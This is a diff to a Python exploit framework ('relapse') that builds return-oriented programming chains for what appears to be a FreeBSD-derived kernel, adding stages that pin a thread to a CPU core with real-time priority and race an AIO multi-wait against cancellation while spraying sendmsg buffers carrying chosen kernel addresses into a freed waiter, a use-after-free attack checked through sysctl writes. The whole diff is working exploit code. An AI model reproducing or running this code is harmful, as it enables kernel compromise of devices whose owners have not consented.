@@ -388,9 +388,9 @@ class RelapseStageMixin:
         group_ids_addr = S + 0x1200
         states_buf = S + 0x1400
         spray_ids = S + 0x1600
-        req_size = AIO_REQ_SIZE
         n_reqs = t['requests']
-        churn_req = (0x80000000 | ((n_reqs * req_size) << 16) | 0x4101) & 0xFFFFFFFF
+        churn_size = n_reqs * 0x38
+        churn_req = (0x80000000 | (churn_size << 16) | 0x4101) & 0xFFFFFFFF
         for _ in range(t['churn_before']):
             r.ioctl_n(0xFFFFFFFF, churn_req, nodes_buf)
         timeout_buf = S + 0x1F00
@@ -525,6 +525,76 @@ class RelapseStageMixin:
         r.set(na_slot, r.addr(name_off))
         return r.build(auto_ending=False)
 
+    def stage_pin_cpu(self, core=9):
+        """Pin thread to a CPU core and set real-time priority.
+        Matches wobkot's pin_to_core + set_rtprio."""
+        print(f'[relapse] Stage: pin_cpu (core={core}, rtprio=REALTIME)')
+        r = self._new_rop()
+        self._diag_marker(r, b'S:PIN_C')
+        S = self.SCRATCH
+
+        SYS_CPUSET_SETAFFINITY = 0x1E8
+        CPU_LEVEL_WHICH = 3
+        CPU_WHICH_TID = 1
+        cpuset_buf = S + 0xA00
+        r.pop_rax(1 << core)
+        r.pop_rdi(cpuset_buf); r.store()
+        r.pop_rax(0)
+        r.pop_rdi(cpuset_buf + 8); r.store()
+        r.align()
+        r.pop_rax(SYS_CPUSET_SETAFFINITY)
+        r.set_args(CPU_LEVEL_WHICH, CPU_WHICH_TID, 0xFFFFFFFFFFFFFFFF, 16)
+        r.set_r8(cpuset_buf)
+        r.qw(r._lk('clean_syscall'))
+
+        SYS_RTPRIO_THREAD = 0x1D2
+        RTP_SET = 1
+        RTP_PRIO_REALTIME = 2
+        rtprio_buf = S + 0xA20
+        r.pop_rax((0x100 << 16) | RTP_PRIO_REALTIME)
+        r.pop_rdi(rtprio_buf); r.store()
+        r.align()
+        r.pop_rax(SYS_RTPRIO_THREAD)
+        r.set_args(RTP_SET, 0, rtprio_buf)
+        r.qw(r._lk('clean_syscall'))
+
+        r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE, conn_fd_loc=self.CONN_FD_LOC)
+        return r.build(auto_ending=False)
+
+    def stage_unpin_cpu(self):
+        """Restore normal scheduling: all cores, no rtprio."""
+        print(f'[relapse] Stage: unpin_cpu')
+        r = self._new_rop()
+        self._diag_marker(r, b'S:UNPIN')
+        S = self.SCRATCH
+
+        SYS_CPUSET_SETAFFINITY = 0x1E8
+        CPU_LEVEL_WHICH = 3
+        CPU_WHICH_TID = 1
+        cpuset_buf = S + 0xA00
+        r.pop_rax(0xFFFFFFFFFFFFFFFF)
+        r.pop_rdi(cpuset_buf); r.store()
+        r.pop_rdi(cpuset_buf + 8); r.store()
+        r.align()
+        r.pop_rax(SYS_CPUSET_SETAFFINITY)
+        r.set_args(CPU_LEVEL_WHICH, CPU_WHICH_TID, 0xFFFFFFFFFFFFFFFF, 16)
+        r.set_r8(cpuset_buf)
+        r.qw(r._lk('clean_syscall'))
+
+        SYS_RTPRIO_THREAD = 0x1D2
+        RTP_SET = 1
+        RTP_PRIO_NORMAL = 0
+        rtprio_buf = S + 0xA20
+        r.pop_rax(0)
+        r.pop_rdi(rtprio_buf); r.store()
+        r.align()
+        r.pop_rax(SYS_RTPRIO_THREAD)
+        r.set_args(RTP_SET, 0, rtprio_buf)
+        r.qw(r._lk('clean_syscall'))
+
+        r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE, conn_fd_loc=self.CONN_FD_LOC)
+        return r.build(auto_ending=False)
+
     def stage_setup_spray_socket(self):
         """Create a socketpair for the sendmsg UAF spray.
         Returns 8B: [spray_fd0(4), spray_fd1(4)]."""
@@ -540,6 +610,103 @@ class RelapseStageMixin:
         buf_slot = r.tcp_send(8)
         r.set(buf_slot, spray_pair)
         r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE, conn_fd_loc=self.CONN_FD_LOC)
+        return r.build(auto_ending=False)
+
+    def stage_race_fire_spray_and_test(self, group_count, group_ids_data,
+                                       cancel_index, spray_fd,
+                                       target_kaddr, mutex_kaddr,
+                                       name, num_reqs, test_value=0x41414141,
+                                       spray_count=0x100):
+        """Combined multi_wait + sendmsg spray + cancel + sysctl test.
+
+        Eliminates the TCP round-trip between race_fire and spray_cancel,
+        so the freed waiter is sprayed immediately without a gap."""
+        print(f'[relapse] Stage: race_fire_spray #{cancel_index}')
+        r = self._new_rop()
+        self._diag_marker(r, b'S:RFSP')
+        S = self.SCRATCH
+        t = self.tune
+        group_ids_addr = S + 0x1200
+        states_buf = S + 0x1400
+
+        timeout_buf = S + 0x1F00
+        r.aio_multi_wait_mode0(group_ids_addr, group_count,
+                                states_buf, timeout_buf)
+        r.pop_rdi(S + 0x1F20); r.store()
+
+        iov_buf = S + 0xE00
+        msghdr_buf = S + 0xD10
+
+        waiter_size = num_reqs * 0x38
+        iov_size = (waiter_size + 15) & ~15
+        iov_count = iov_size // 16
+
+        r.pop_rax(target_kaddr)
+        r.pop_rdi(iov_buf + 0x00); r.store()
+        r.pop_rax(0)
+        r.pop_rdi(iov_buf + 0x08); r.store()
+        r.pop_rax(mutex_kaddr)
+        r.pop_rdi(iov_buf + 0x10); r.store()
+        r.pop_rax(0)
+        r.pop_rdi(iov_buf + 0x18); r.store()
+
+        r.pop_rax(0)
+        r.pop_rdi(msghdr_buf + 0x00); r.store()
+        r.pop_rdi(msghdr_buf + 0x08); r.store()
+        r.pop_rax(iov_buf)
+        r.pop_rdi(msghdr_buf + 0x10); r.store()
+        r.pop_rax(iov_count)
+        r.pop_rdi(msghdr_buf + 0x18); r.store()
+        r.pop_rax(0)
+        r.pop_rdi(msghdr_buf + 0x20); r.store()
+        r.pop_rdi(msghdr_buf + 0x28); r.store()
+
+        SYS_SENDMSG = 0x1C
+        for _ in range(spray_count):
+            r.align()
+            r.pop_rax(SYS_SENDMSG)
+            r.set_args(spray_fd, msghdr_buf, 0)
+            r.qw(r._lk('clean_syscall'))
+
+        gid = struct.unpack_from('<I', group_ids_data, cancel_index * 4)[0]
+        r.align()
+        cancel_rdi = r.pos() + 8
+        r.pop_rdi(0)
+        r.pop_rdx(states_buf); r.pop_rsi(1)
+        r.call_lk('aio_multi_cancel')
+
+        out_buf = S + 0x1F00
+        lenp = S + 0x1F10
+        val_buf = S + 0x1F18
+        r.pop_rax(4)
+        r.pop_rdi(lenp); r.store()
+        r.align()
+        na_slot = r.pos() + 8
+        r.pop_rdi(0); r.pop_rdx(lenp); r.pop_rsi(out_buf); r.pop_rcx(0)
+        r.call_lk('sysctlbyname')
+        r.pop_rax(test_value)
+        r.pop_rdi(val_buf); r.store()
+        r.align()
+        r.set_r8(4)
+        nw_slot = r.pos() + 8
+        r.pop_rdi(0); r.pop_rdx(0); r.pop_rsi(0); r.pop_rcx(val_buf)
+        r.call_lk('sysctlbyname')
+        r.pop_rax(4)
+        r.pop_rdi(lenp); r.store()
+        r.align()
+        nr_slot = r.pos() + 8
+        r.pop_rdi(0); r.pop_rdx(lenp); r.pop_rsi(out_buf + 4); r.pop_rcx(0)
+        r.call_lk('sysctlbyname')
+        r.pop_rdi(out_buf + 8); r.store()
+        buf_slot = r.tcp_send(12)
+        r.set(buf_slot, out_buf)
+        r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE, conn_fd_loc=self.CONN_FD_LOC)
+        gid_off = r.place(struct.pack('<I', gid))
+        name_off = r.place(name.encode() + b'\x00')
+        r.set(cancel_rdi, r.addr(gid_off))
+        r.set(na_slot, r.addr(name_off))
+        r.set(nw_slot, r.addr(name_off))
+        r.set(nr_slot, r.addr(name_off))
         return r.build(auto_ending=False)
 
     def stage_cancel_spray_and_test(self, group_ids_data, cancel_index,
